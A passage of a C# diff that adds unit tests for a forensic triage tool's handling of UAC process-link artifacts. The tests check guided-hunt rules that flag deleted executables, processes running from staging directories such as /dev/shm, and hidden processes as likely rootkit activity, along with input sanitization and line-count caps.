+                    "lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/100/exe -> /usr/sbin/sshd (deleted)\r\n" +
+                    "ls: cannot read symbolic link '/proc/1/exe': Permission denied\r\n",
+                    new UTF8Encoding(false));
+
+                File.WriteAllText(Path.Combine(procDir, "ls_-l_proc_pid_cwd.txt"),
+                    paddedCwd + "\r\n" +
+                    "lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/100/cwd -> /\r\n",
+                    new UTF8Encoding(false));
+
+                File.WriteAllText(Path.Combine(procDir, "hidden_pids_for_ps_command.txt"),
+                    "939\r\n977\r\n43168\r\ngarbage-line\r\n",
+                    new UTF8Encoding(false));
+
+                CaseData c = CaseManager.LoadCaseFromFolder(dir);
+                c.FactStore = FactStore.BuildFromCase(c);
+
+                string linksCsv = CaseManager.ResolveArtifactPath(c, ArtifactNames.UacProcessLinksCsv);
+                string hiddenCsv = CaseManager.ResolveArtifactPath(c, ArtifactNames.UacHiddenProcessesCsv);
+                if (string.IsNullOrEmpty(linksCsv) || !File.Exists(linksCsv)) return false;
+                if (string.IsNullOrEmpty(hiddenCsv) || !File.Exists(hiddenCsv)) return false;
+
+                string evidenceIndex = File.ReadAllText(CaseManager.ResolveArtifactPath(c, ArtifactNames.UacEvidenceIndexCsv));
+                if (evidenceIndex.IndexOf("running_processes_full_paths.txt", StringComparison.OrdinalIgnoreCase) < 0 ||
+                    evidenceIndex.IndexOf("hidden_pids_for_ps_command.txt", StringComparison.OrdinalIgnoreCase) < 0 ||
+                    evidenceIndex.IndexOf("normalized-source", StringComparison.OrdinalIgnoreCase) < 0)
+                    return false;
+
+                // Verify control char sanitization and Details separator escaping on PID 800.
+                Fact pid800 = c.FactStore.Facts.FirstOrDefault(f =>
+                    string.Equals(f.Source, UacProcessLinkNormalizer.SourceName, StringComparison.Ordinal) &&
+                    HasEntity(f, "ProcessId", "800"));
+                if (pid800 == null) return false;
+                if ((pid800.Details ?? "").IndexOf('\x1b') >= 0) return false;
+                if ((pid800.Details ?? "").IndexOf("weird%3Bdeleted%3Dfalse", StringComparison.Ordinal) < 0) return false;
+
+                // Verify guided hunt fires PROC-002 (High), PROC-003 (High), and ROOTKIT-001 (High).
+                GuidedHuntResult hunt = GuidedHuntPack.Evaluate(c, true);
+                GuidedHuntRuleMatch proc2 = hunt.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-002", StringComparison.Ordinal));
+                GuidedHuntRuleMatch proc3 = hunt.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-003", StringComparison.Ordinal));
+                GuidedHuntRuleMatch rootkit = hunt.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ROOTKIT-001", StringComparison.Ordinal));
+                if (proc2 == null || !string.Equals(proc2.Severity, "High", StringComparison.Ordinal)) return false;
+                if (proc3 == null || !string.Equals(proc3.Severity, "High", StringComparison.Ordinal)) return false;
+                if (rootkit == null || !string.Equals(rootkit.Severity, "High", StringComparison.Ordinal)) return false;
+                if ((rootkit.Summary ?? "").IndexOf("977 -> \"/dev/shm/kit/top\" (deleted)", StringComparison.Ordinal) < 0) return false;
+                if ((rootkit.Summary ?? "").IndexOf("ignored 1 PID(s)", StringComparison.Ordinal) < 0) return false;
+
+                // 3. Caps check: 4,096 char line cap + 50,000 line count cap.
+                Directory.CreateDirectory(capDir);
+                File.WriteAllText(Path.Combine(capDir, "uac.log"), "UAC version: 3.1.0");
+                string capProcDir = Path.Combine(capDir, "live_response", "process");
+                Directory.CreateDirectory(capProcDir);
+                using (var sw = new StreamWriter(Path.Combine(capProcDir, "running_processes_full_paths.txt"), false, new UTF8Encoding(false)))
+                {
+                    sw.WriteLine("lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/1/exe -> /tmp/" + new string('a', 4200));
+                    for (int i = 2; i <= 50005; i++)
+                        sw.WriteLine("lrwxrwxrwx 1 root root 0 Mar 24 19:38 /proc/" + i.ToString(CultureInfo.InvariantCulture) + "/exe -> /usr/bin/app");
+                }
+                var capWarnings = new List<string>();
+                UacProcessLinkDeriver.DeriveInto(capDir, capDir, capWarnings);
+                string capCsv = Path.Combine(capDir, ArtifactNames.UacProcessLinksCsv);
+                if (!File.Exists(capCsv)) return false;
+                List<Fact> capFacts = UacProcessLinkNormalizer.ToFacts(capCsv);
+                // Line 1 was oversized (skipped); lines 2..50000 = 49,999 valid rows; lines 50001..50005 capped.
+                if (capFacts.Count != 49999) return false;
+                bool warnedCap = capWarnings.Any(w => w.IndexOf("50000 lines", StringComparison.Ordinal) >= 0);
+                bool warnedSkip = capWarnings.Any(w => w.IndexOf("oversized", StringComparison.OrdinalIgnoreCase) >= 0);
+                return warnedCap && warnedSkip;
+            }
+            finally
+            {
+                TryDeleteDir(dir);
+                TryDeleteDir(capDir);
+            }
+        }
+
+        private static bool GuidedHunt_unix_proc_002_003_and_rootkit_001_rules()
+        {
+            // 1. GH-UNIX-PROC-002: deleted daemon outside staging -> Low with package-upgrade note; deleted in staging -> High.
+            Fact daemonDel = CreateFact("exe_daemon", DateTime.MinValue, "UacProcessLink", "ProcessExeLink",
+                "ProcessId", "412", "Path", "/usr/sbin/sshd");
+            daemonDel.Details = "pid=412; link_type=exe; target=/usr/sbin/sshd; deleted=true; source=live_response/process/running_processes_full_paths.txt";
+            GuidedHuntResult rLow2 = GuidedHuntPack.Evaluate(CreateSyntheticCase("Proc2Low", daemonDel), true);
+            GuidedHuntRuleMatch mLow2 = rLow2.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-002", StringComparison.Ordinal));
+            if (mLow2 == null || !string.Equals(mLow2.Severity, "Low", StringComparison.Ordinal)) return false;
+            if ((mLow2.Summary ?? "").IndexOf("check for recent package upgrades", StringComparison.OrdinalIgnoreCase) < 0) return false;
+            if (!rLow2.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-PROC-002", StringComparison.Ordinal))) return false;
+
+            Fact stagingDel = CreateFact("exe_stage", DateTime.MinValue, "UacProcessLink", "ProcessExeLink",
+                "ProcessId", "977", "Path", "/dev/shm/kit/top");
+            stagingDel.Details = "pid=977; link_type=exe; target=/dev/shm/kit/top; deleted=true; source=live_response/process/running_processes_full_paths.txt";
+            GuidedHuntResult rHigh2 = GuidedHuntPack.Evaluate(CreateSyntheticCase("Proc2High", stagingDel), true);
+            GuidedHuntRuleMatch mHigh2 = rHigh2.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-002", StringComparison.Ordinal));
+            if (mHigh2 == null || !string.Equals(mHigh2.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!string.Equals(mHigh2.AttackTechniqueId, "T1070.004", StringComparison.Ordinal)) return false;
+
+            // 2. GH-UNIX-PROC-003: staging cwd alone -> Medium; staging cwd + staging/deleted exe same PID -> High; XDG cwd -> no match.
+            Fact cwdTmp = CreateFact("cwd_tmp", DateTime.MinValue, "UacProcessLink", "ProcessCwdLink",
+                "ProcessId", "501", "Path", "/tmp");
+            cwdTmp.Details = "pid=501; link_type=cwd; target=/tmp; deleted=false; source=live_response/process/ls_-l_proc_pid_cwd.txt";
+            Fact normalExe = CreateFact("exe_501", DateTime.MinValue, "UacProcessLink", "ProcessExeLink",
+                "ProcessId", "501", "Path", "/usr/bin/python3");
+            normalExe.Details = "pid=501; link_type=exe; target=/usr/bin/python3; deleted=false; source=live_response/process/running_processes_full_paths.txt";
+            GuidedHuntResult rMed3 = GuidedHuntPack.Evaluate(CreateSyntheticCase("Proc3Med", cwdTmp, normalExe), true);
+            GuidedHuntRuleMatch mMed3 = rMed3.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-003", StringComparison.Ordinal));
+            if (mMed3 == null || !string.Equals(mMed3.Severity, "Medium", StringComparison.Ordinal)) return false;
+            if (!rMed3.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-PROC-003", StringComparison.Ordinal))) return false;
+
+            Fact cwdKit = CreateFact("cwd_kit", DateTime.MinValue, "UacProcessLink", "ProcessCwdLink",
+                "ProcessId", "977", "Path", "/dev/shm/kit");
+            cwdKit.Details = "pid=977; link_type=cwd; target=/dev/shm/kit; deleted=false; source=live_response/process/ls_-l_proc_pid_cwd.txt";
+            GuidedHuntResult rHigh3 = GuidedHuntPack.Evaluate(CreateSyntheticCase("Proc3High", cwdKit, stagingDel), true);
+            GuidedHuntRuleMatch mHigh3 = rHigh3.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-PROC-003", StringComparison.Ordinal));
+            if (mHigh3 == null || !string.Equals(mHigh3.Severity, "High", StringComparison.Ordinal)) return false;
+
+            Fact cwdXdg = CreateFact("cwd_xdg", DateTime.MinValue, "UacProcessLink", "ProcessCwdLink",
+                "ProcessId", "600", "Path", "/home/alice/.local/bin");
+            cwdXdg.Details = "pid=600; link_type=cwd; target=/home/alice/.local/bin; deleted=false";
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("Proc3Xdg", cwdXdg), true)).Contains("GH-UNIX-PROC-003"))
+                return false;
+
+            // 3. GH-UNIX-ROOTKIT-001: race-only PID gives NO match; confirmed PID + race PID gives High with T1014/T1564.
+            Fact racePid = CreateFact("hid_race", DateTime.MinValue, "UacHiddenProcess", "HiddenProcessObserved",
+                "ProcessId", "43168");
+            racePid.Details = "pid=43168; has_exe=false; exe_deleted=false";
+            if (RuleIdSet(GuidedHuntPack.Evaluate(CreateSyntheticCase("RootkitRaceOnly", racePid), true))
+                .Contains("GH-UNIX-ROOTKIT-001"))
+                return false;
+
+            Fact confirmedPid = CreateFact("hid_977", DateTime.MinValue, "UacHiddenProcess", "HiddenProcessObserved",
+                "ProcessId", "977", "Path", "/dev/shm/kit/top");
+            confirmedPid.Details = "pid=977; has_exe=true; exe_target=/dev/shm/kit/top; exe_deleted=true";
+            GuidedHuntResult rRk = GuidedHuntPack.Evaluate(CreateSyntheticCase("RootkitHit", confirmedPid, racePid), true);
+            GuidedHuntRuleMatch mRk = rRk.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ROOTKIT-001", StringComparison.Ordinal));
+            if (mRk == null || !string.Equals(mRk.Severity, "High", StringComparison.Ordinal)) return false;
+            if (!string.Equals(mRk.AttackTechniqueId, "T1014, T1564", StringComparison.Ordinal)) return false;
+            if ((mRk.Summary ?? "").IndexOf("977 -> \"/dev/shm/kit/top\" (deleted)", StringComparison.Ordinal) < 0) return false;
+            if ((mRk.Summary ?? "").IndexOf("ignored 1 PID(s)", StringComparison.Ordinal) < 0) return false;
+            if (!mRk.FactIds.Contains("hid_977") || mRk.FactIds.Contains("hid_race")) return false;
+            if (!rRk.HypothesisTemplates.Any(h => string.Equals(h.Id, "GH-HYP-UNIX-ROOTKIT-001", StringComparison.Ordinal))) return false;
+
+            // 4. Fallback correlation: unenriched UacHiddenProcess matched via UacProcessLink exe fact.
+            Fact fallbackHidden = CreateFact("hid_fb", DateTime.MinValue, "UacHiddenProcess", "HiddenProcessObserved",
+                "ProcessId", "977");
+            fallbackHidden.Details = "pid=977; has_exe=false; exe_deleted=false; source=live_response/process/hidden_pids_for_ps_command.txt";
+            GuidedHuntResult rFb = GuidedHuntPack.Evaluate(CreateSyntheticCase("RootkitFallback", fallbackHidden, stagingDel), true);
+            GuidedHuntRuleMatch mFb = rFb.RuleMatches.FirstOrDefault(x => string.Equals(x.Id, "GH-UNIX-ROOTKIT-001", StringComparison.Ordinal));
+            return mFb != null &&
+                string.Equals(mFb.Severity, "High", StringComparison.Ordinal) &&
+                (mFb.Summary ?? "").IndexOf("977 -> \"/dev/shm/kit/top\" (deleted)", StringComparison.Ordinal) >= 0;
         }
 
         private static void TryDeleteDir(string path)
